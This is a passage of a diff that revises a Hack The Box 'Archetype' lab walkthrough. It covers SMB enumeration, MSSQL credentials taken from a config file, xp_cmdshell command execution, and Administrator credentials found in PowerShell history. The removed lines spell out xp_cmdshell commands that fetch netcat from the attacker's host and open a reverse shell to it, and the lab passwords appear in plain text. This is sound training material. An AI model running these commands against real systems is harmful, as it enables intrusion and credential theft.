@@ -1,11 +1,11 @@
-# Hack The Box — Archetype
+# Hack The Box - Archetype
 
-![Platform](https://img.shields.io/badge/Platform-Hack%20The%20Box-black?style=for-the-badge&logo=hackthebox)
-![OS](https://img.shields.io/badge/OS-Windows-blue?style=for-the-badge)
-![Difficulty](https://img.shields.io/badge/Difficulty-Very%20Easy-success?style=for-the-badge)
-![Status](https://img.shields.io/badge/Status-User%20%7C%20Administrator-success?style=for-the-badge)
+![Hack The Box](https://img.shields.io/badge/Platform-Hack%20The%20Box-green)
+![OS](https://img.shields.io/badge/OS-Windows-blue)
+![Difficulty](https://img.shields.io/badge/Difficulty-Very%20Easy-brightgreen)
+![Status](https://img.shields.io/badge/Status-User%20%7C%20Administrator-success)
 
-## Overview
+## 1. Machine Overview
 
 | Field | Details |
 |---|---|
@@ -13,329 +13,187 @@
 | Platform | Hack The Box |
 | Operating System | Windows |
 | Difficulty | Very Easy |
-| Target IP | `TARGET_IP` |
-| Initial Access | MSSQL Command Execution |
-| Privilege Escalation | Credential Discovery |
-| Final Access | Administrator |
+| Initial Access | SMB Enumeration |
+| Privilege Escalation | PowerShell History Credentials |
+| User | sql_svc |
+| Administrator | Administrator |
 
-## Attack Path
+## 2. Attack Path
 
-```text
-Nmap Reconnaissance
-        |
-        v
-SMB Enumeration
-        |
-        v
-Anonymous Access to Backups Share
-        |
-        v
-Download prod.dtsConfig
-        |
-        v
-MSSQL Credentials Discovery
-        |
-        v
-MSSQL Authentication
-        |
-        v
-Enable xp_cmdshell
-        |
-        v
-Remote Command Execution
-        |
-        v
-Reverse Shell — sql_svc
-        |
-        v
-PowerShell History Enumeration
-        |
-        v
-Administrator Credentials
-        |
-        v
-Administrator Access
-```
+The machine can be compromised through the following sequence:
 
-## 1. Initial Reconnaissance
+1. Perform initial Nmap reconnaissance.
+2. Enumerate SMB shares.
+3. Discover the accessible `backups` share.
+4. Download and inspect `prod.dtsConfig`.
+5. Extract MSSQL credentials from the configuration file.
+6. Connect to MSSQL using Windows authentication.
+7. Enable `xp_cmdshell`.
+8. Obtain a reverse shell as `sql_svc`.
+9. Enumerate PowerShell command history.
+10. Recover Administrator credentials.
+11. Connect as Administrator and retrieve the root flag.
 
-The first step was to scan the target to identify exposed ports, running services, and potential entry points.
+---
+
+## 3. Initial Reconnaissance
+
+The first step is to scan the target and identify open ports and running services.
 
 ```bash
 nmap -sC -sV -p- -oN nmap_initial TARGET_IP
 ```
 
-### Key Findings
+The scan helps identify exposed services, including SMB and MSSQL-related attack surfaces.
 
-The important services to investigate include:
+![Nmap Initial Scan](01-nmap-initial.png)
 
-| Port | Service | Description |
-|---|---|---|
-| 135 | MSRPC | Microsoft RPC |
-| 139 | NetBIOS | SMB over NetBIOS |
-| 445 | SMB | Windows file sharing |
-| 1433 | MSSQL | Microsoft SQL Server |
-| 5985 | WinRM | Windows Remote Management |
+## 4. SMB Enumeration
 
-The SMB and MSSQL services were particularly important because they provided the initial attack path.
-
-## 2. SMB Enumeration
-
-After identifying SMB, I enumerated the available shares without providing credentials.
+Next, enumerate available SMB shares using a null session.
 
 ```bash
 smbclient -L //TARGET_IP -N
 ```
 
-### Finding
+The enumeration reveals accessible shares that may contain useful files.
 
-An interesting share named:
+![SMB Enumeration](02-smb-enumeration.png)
 
-```text
-backups
-```
+## 5. Accessing the Backups Share
 
-was accessible without authentication.
-
-I then attempted to connect to it:
+Connect to the discovered `backups` share.
 
 ```bash
 smbclient //TARGET_IP/backups -N
 ```
 
-## 3. Sensitive File Discovery
-
-Inside the `backups` share, I discovered a configuration file:
-
-```text
-prod.dtsConfig
-```
-
-I downloaded the file:
+Download the configuration file:
 
 ```bash
 get prod.dtsConfig
 ```
 
-After returning to the local terminal, I inspected its contents:
+![SMB Backups Share](03-smb-backups-share.png)
+
+## 6. Extracting MSSQL Credentials
+
+Inspect the downloaded configuration file.
 
 ```bash
 cat prod.dtsConfig
 ```
 
-### Credential Discovery
+The file contains database connection information, including credentials for the SQL service account.
 
-The configuration file contained MSSQL connection details, including credentials stored in plaintext.
+Recovered credentials:
 
 ```text
 Username: ARCHETYPE\sql_svc
 Password: M3g4c0rp123
 ```
 
-This information provided a valid authentication path to the Microsoft SQL Server service.
+![Configuration Credentials](04-config-credentials.png)
 
-## 4. MSSQL Authentication
+## 7. Connecting to MSSQL
 
-With the recovered credentials, I used Impacket's MSSQL client to authenticate to the database server.
+Use Impacket to authenticate to the MSSQL service.
 
 ```bash
 impacket-mssqlclient -windows-auth ARCHETYPE/sql_svc:M3g4c0rp123@TARGET_IP
 ```
 
-After successfully connecting, I checked the SQL Server environment and prepared to test command execution.
+Successful authentication provides an interactive SQL prompt.
 
-## 5. Enabling xp_cmdshell
+![MSSQL Authentication](05-mssql-authentication.png)
 
-The SQL Server extended stored procedure `xp_cmdshell` allows SQL commands to execute operating system commands.
+## 8. Enabling xp_cmdshell
 
-First, I enabled advanced configuration options:
+The next step is to enable `xp_cmdshell`, which allows operating system commands to be executed through SQL Server.
 
 ```sql
 EXEC sp_configure 'show advanced options', 1;
 RECONFIGURE;
 ```
 
-Then I enabled `xp_cmdshell`:
-
 ```sql
 EXEC sp_configure 'xp_cmdshell', 1;
 RECONFIGURE;
 ```
 
-### Verify Command Execution
-
-I tested whether operating system commands could be executed:
+Test command execution:
 
 ```sql
 EXEC xp_cmdshell 'whoami';
 ```
 
-The expected service account identity was:
+![xp_cmdshell](06-xp-cmdshell.png)
+
+## 9. Obtaining a Reverse Shell
+
+After confirming command execution, use the SQL command execution capability to establish a reverse shell.
+
+A Netcat listener is prepared on the attacking machine:
+
+```bash
+nc -lvnp 4444
+```
+
+Transfer the Netcat executable to the target and execute it through `xp_cmdshell`.
+
+The resulting shell provides access as:
 
 ```text
 archetype\sql_svc
 ```
 
-This confirmed remote command execution through MSSQL.
+![Reverse Shell](07-reverse-shell.png)
 
-## 6. Initial Access — Reverse Shell
+## 10. Enumerating PowerShell History
 
-To obtain an interactive Windows shell, I prepared a Windows Netcat executable and transferred it to the target.
+After obtaining the shell, enumerate the PowerShell history file.
 
-### Attacker Machine — HTTP Server
-
-From the directory containing `nc64.exe`, I started a temporary HTTP server:
-
-```bash
-python3 -m http.server 80
-```
-
-### Attacker Machine — Netcat Listener
-
-In another terminal, I started a listener:
-
-```bash
-sudo nc -lvnp 443
-```
-
-### Target Machine — Download Netcat
-
-Using the MSSQL command interface, I downloaded the executable:
-
-```sql
-EXEC xp_cmdshell 'powershell -c "cd C:\Users\sql_svc\Downloads; wget http://YOUR_IP/nc64.exe -outfile nc64.exe"';
-```
-
-Replace `YOUR_IP` with your attacker machine's VPN IP address.
-
-### Execute the Reverse Shell
-
-```sql
-EXEC xp_cmdshell 'powershell -c "cd C:\Users\sql_svc\Downloads; .\nc64.exe -e cmd.exe YOUR_IP 443"';
-```
-
-The listener should receive a connection from the target.
-
-### Verify the Initial User
-
-```cmd
-whoami
-```
-
-Expected identity:
-
-```text
-archetype\sql_svc
-```
-
-## 7. User Flag
-
-After obtaining the shell as `sql_svc`, I navigated to the user's Desktop directory.
-
-```cmd
-cd C:\Users\sql_svc\Desktop
-```
-
-I then read the user flag:
-
-```cmd
-type user.txt
-```
-
-<badge color="success">User Access</badge>
-
-## 8. Privilege Escalation — PowerShell History
-
-After obtaining the initial foothold, I investigated files that could contain sensitive information.
-
-Windows PowerShell stores command history using the PSReadLine module.
-
-The history file is located at:
-
-```text
-C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
-```
-
-I inspected its contents:
-
-```cmd
+```powershell
 type C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 ```
 
-### Credential Discovery
-
-The history file contained a command used to map the backups share with Administrator credentials:
-
-```text
-net.exe use T: \\Archetype\backups /user:administrator MEGACORP_4dm1n!!
-```
-
-This exposed the Administrator password in plaintext.
+The history reveals a previously executed command containing Administrator credentials.
 
 Recovered credentials:
 
-| Username | Password |
-|---|---|
-| administrator | `MEGACORP_4dm1n!!` |
+```text
+Username: administrator
+Password: MEGACORP_4dm1n!!
+```
 
-## 9. Administrator Access
+![PowerShell History](08-powershell-history.png)
 
-With the recovered credentials, I authenticated remotely using Evil-WinRM.
+## 11. Administrator Access
+
+Use Evil-WinRM to authenticate with the recovered Administrator credentials.
 
 ```bash
 evil-winrm -i TARGET_IP -u administrator -p 'MEGACORP_4dm1n!!'
 ```
 
-After successful authentication, I navigated to the Administrator Desktop:
+After successful authentication, enumerate the Administrator desktop and retrieve the root flag.
 
 ```powershell
 cd C:\Users\Administrator\Desktop
-```
-
-I retrieved the root flag:
-
-```powershell
+dir
 type root.txt
 ```
 
-<badge color="success">Administrator Access</badge>
-
-## 10. Lessons Learned
-
-- Anonymous SMB access can expose sensitive files.
-- Configuration files should never contain plaintext credentials.
-- MSSQL permissions must be carefully restricted.
-- Enabling `xp_cmdshell` can introduce operating system command execution risks.
-- PowerShell command history can expose sensitive credentials.
-- Password reuse between services and accounts can lead to full system compromise.
-- Sensitive files and administrative credentials should be protected with appropriate access controls.
-
-## 11. Tools Used
-
-| Tool | Purpose |
-|---|---|
-| Nmap | Port and service enumeration |
-| SMBClient | SMB share enumeration and file retrieval |
-| Impacket | MSSQL authentication |
-| Netcat | Reverse shell listener |
-| Python HTTP Server | File transfer |
-| PowerShell | Remote command execution |
-| Evil-WinRM | Remote Windows administration |
-
-## 12. Final Summary
-
-The attack chain began with anonymous access to an SMB backup share. A configuration file exposed MSSQL credentials, which allowed authentication to SQL Server.
-
-After enabling `xp_cmdshell`, operating system command execution was achieved and an interactive shell was obtained as `sql_svc`.
-
-Further enumeration revealed an Administrator password inside the PowerShell command history. These credentials provided full Administrator access.
-
-**Final Result:** User + Administrator
+![Administrator Access](09-administrator-access.png)
 
 ---
 
-**Machine:** Archetype  
-**Platform:** Hack The Box  
-**Operating System:** Windows  
-**Difficulty:** Very Easy  
-**Status:** Completed
+## 12. Lessons Learned
+
+This machine demonstrates several important penetration testing concepts:
+
+- Network reconnaissance with Nmap.
+- SMB share enumeration.
+- Identifying sensitive information in configuration files.
+- MSSQL authentication using Impacket.
+- Abuse of `xp_cmdshell` for operating system
